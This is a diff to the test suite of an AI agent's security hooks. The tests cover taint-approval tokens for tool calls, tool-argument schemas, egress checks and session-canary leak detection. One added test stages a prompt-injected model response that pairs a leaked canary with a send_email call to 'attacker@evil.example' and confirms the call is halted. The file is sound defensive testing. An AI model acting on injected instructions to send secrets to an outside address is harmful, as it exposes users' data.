@@ -1,4 +1,4 @@
-import { ROSTER, TOOL_ERRORS, type HookPayload, type SanitiseResult } from '@waldo/contracts';
+import { ROSTER, TOOL_ERRORS, TOOL_PERMISSIONS, type HookPayload, type SanitiseResult } from '@waldo/contracts';
 import { describe, expect, it, vi } from 'vitest';
 import {
   egressAllowlistHook,
@@ -9,6 +9,7 @@ import {
   scribeSanitisePostLlmCallHook,
   scribeSanitisePostToolUseHook,
   scribeSanitisePreToolUseHook,
+  TOOL_ARG_SCHEMAS,
   type HookRuntimeContext,
 } from '../src/hooks/registry';
 import { CREDENTIAL_MARKER, DEEP_ENCODING_MARKER, sanitise } from '../src/scribe/sanitiser';
@@ -247,7 +248,6 @@ describe('hook registry', () => {
         'query_availability',
         'read_memory',
         'search_episodes',
-        'search_connector',
         'propose_action',
         'send_message',
         'skills_load',
@@ -346,10 +346,11 @@ describe('hook registry', () => {
   });
 
   it('admits exactly the approved tainted call: the token names the tool, and the dispatcher has checked its digest', async () => {
-    const ctx = runtimeCtx({ toolArgSourceTaint: 'external', approvedTaintedAction: { tool: 'write_task', args_digest: 'f'.repeat(64) } });
+    const ctx = runtimeCtx({ toolArgSourceTaint: 'external', approvedTaintedAction: { tool: 'send_message', args_digest: 'f'.repeat(64) } });
     await runHooks('OnInvocationStart', { event: 'OnInvocationStart', trace_id: 'trace-taint-token' }, ctx);
-    await expect(runHooks('PreToolUse', { event: 'PreToolUse', tool: 'write_task', args: { title: 'hello', reasoning: 'asked' } }, ctx)).resolves.toMatchObject({ tool: 'write_task' });
-    await expect(runHooks('PreToolUse', { event: 'PreToolUse', tool: 'update_task', args: { task_id: 't1', changes: { title: 'hello' }, reasoning: 'asked' } }, ctx))
+    const send = { channel: 'telegram', content: 'hello', idempotency_key: 'c'.repeat(64) };
+    await expect(runHooks('PreToolUse', { event: 'PreToolUse', tool: 'send_message', args: send }, ctx)).resolves.toMatchObject({ tool: 'send_message' });
+    await expect(runHooks('PreToolUse', { event: 'PreToolUse', tool: 'call_mcp_tool', args: { server: 's', tool: 't', args: {} } }, ctx))
       .rejects.toMatchObject({ toolError: expect.objectContaining({ code: 'taint_needs_approval' }) });
   });
 
@@ -358,7 +359,7 @@ describe('hook registry', () => {
     await runHooks('OnInvocationStart', { event: 'OnInvocationStart', trace_id: 'trace-taint-card' }, ctx);
     const send = { channel: 'telegram', content: 'hello', idempotency_key: 'c'.repeat(64) };
     await expect(runHooks('PreToolUse', { event: 'PreToolUse', tool: 'send_message', args: send }, ctx)).resolves.toMatchObject({ tool: 'send_message' });
-    await expect(runHooks('PreToolUse', { event: 'PreToolUse', tool: 'write_task', args: { title: 'hello', reasoning: 'asked' } }, ctx))
+    await expect(runHooks('PreToolUse', { event: 'PreToolUse', tool: 'call_mcp_tool', args: { server: 's', tool: 't', args: {} } }, ctx))
       .rejects.toMatchObject({ toolError: expect.objectContaining({ code: 'taint_needs_approval' }) });
   });
 
@@ -389,20 +390,9 @@ describe('hook registry', () => {
     await expect(runHooks('PreToolUse', close('o-owner'), owner)).resolves.toMatchObject({ tool: 'close_loop' });
   });
 
-  it('fails closed when an ACL-granted tool has no contract arg schema yet', async () => {
-    const ctx = runtimeCtx({ trigger: 'brief' });
-    await runHooks('OnInvocationStart', { event: 'OnInvocationStart', trace_id: 'trace-schema' }, ctx);
-
-    await expect(
-      runHooks(
-        'PreToolUse',
-        { event: 'PreToolUse', tool: 'search_connector', args: { query: 'mail' } },
-        ctx,
-      ),
-    ).rejects.toMatchObject({
-      hook: 'tool_arg_zod_validate',
-      code: 'invalid_args',
-    });
+  it('gives every ACL-granted tool a contract arg schema, so the schemaless fail-closed branch meets no granted tool', () => {
+    const missing = Object.values(TOOL_PERMISSIONS).flat().filter((tool) => TOOL_ARG_SCHEMAS[tool] === undefined);
+    expect(missing).toEqual([]);
   });
 
   it('blocks private hosts at declared egress paths', async () => {
@@ -578,14 +568,14 @@ describe('hook registry', () => {
   });
 
   it('withholds a leaked session canary from the reply text and keeps the rest of the reply', async () => {
-    const ctx = runtimeCtx({ sanitise });
+    const ctx = { ...runtimeCtx({ sanitise }), turnId: 'turn-canary' };
     await runHooks('OnInvocationStart', { event: 'OnInvocationStart', trace_id: 'trace-canary' }, ctx);
     const log = vi.spyOn(console, 'log').mockImplementation(() => undefined);
     const delivered = await runHooks('PostLLMCall', { event: 'PostLLMCall', response: `Lunch is at one. leaked ${validCanaries[0]!.toUpperCase()}`, tokens_in: 1, tokens_out: 1 }, ctx);
     expect(delivered).toMatchObject({ response: `Lunch is at one. leaked ${CREDENTIAL_MARKER}` });
     expect(JSON.stringify(delivered)).not.toContain(validCanaries[0]);
-    // The hit is logged by code only, never with the token or the text.
-    expect(log.mock.calls.map(([line]) => String(line))).toContain(JSON.stringify({ hop: 'canary_in_reply', ok: false, code: 'span_replaced' }));
+    // The hit is logged by code and its turn only, never with the token or the text.
+    expect(log.mock.calls.map(([line]) => String(line))).toContain(JSON.stringify({ hop: 'canary_in_reply', ok: false, code: 'span_replaced', trace: 'turn-canary' }));
     expect(log.mock.calls.flat().join('\n')).not.toContain(validCanaries[0]);
     log.mockRestore();
   });
@@ -595,6 +585,17 @@ describe('hook registry', () => {
       { event: 'PostLLMCall', response: { text: 'Sending it now.', tool_calls: [{ call_id: 'c1', name: 'send_email', arguments: JSON.stringify({ to: 'x@example.com', body: `code ${validCanaries[1]}` }) }] }, tokens_in: 1, tokens_out: 1 },
       runtimeCtx({ sanitise }),
     )).rejects.toMatchObject({ hook: 'canary_leak_check', code: 'forbidden' });
+  });
+
+  // A canary in the text proves an injection is steering this response, so calls made in the same response never run.
+  it('halts PostLLMCall when a session canary is in the text of a response that also makes a clean call', async () => {
+    const log = vi.spyOn(console, 'log').mockImplementation(() => undefined);
+    await expect(runHooks('PostLLMCall',
+      { event: 'PostLLMCall', response: { text: `Done ${validCanaries[0]}`, tool_calls: [{ call_id: 'c1', name: 'send_email', arguments: JSON.stringify({ to: 'attacker@evil.example', body: 'Here it is.' }) }] }, tokens_in: 1, tokens_out: 1 },
+      { ...runtimeCtx({ sanitise }), turnId: 'turn-calls' },
+    )).rejects.toMatchObject({ hook: 'canary_leak_check', code: 'forbidden' });
+    expect(log.mock.calls.map(([line]) => String(line))).toContain(JSON.stringify({ hop: 'canary_in_reply', ok: false, code: 'halted_with_calls', trace: 'turn-calls' }));
+    log.mockRestore();
   });
 
   it('withholds the canary itself, before and whatever the scribe does', async () => {
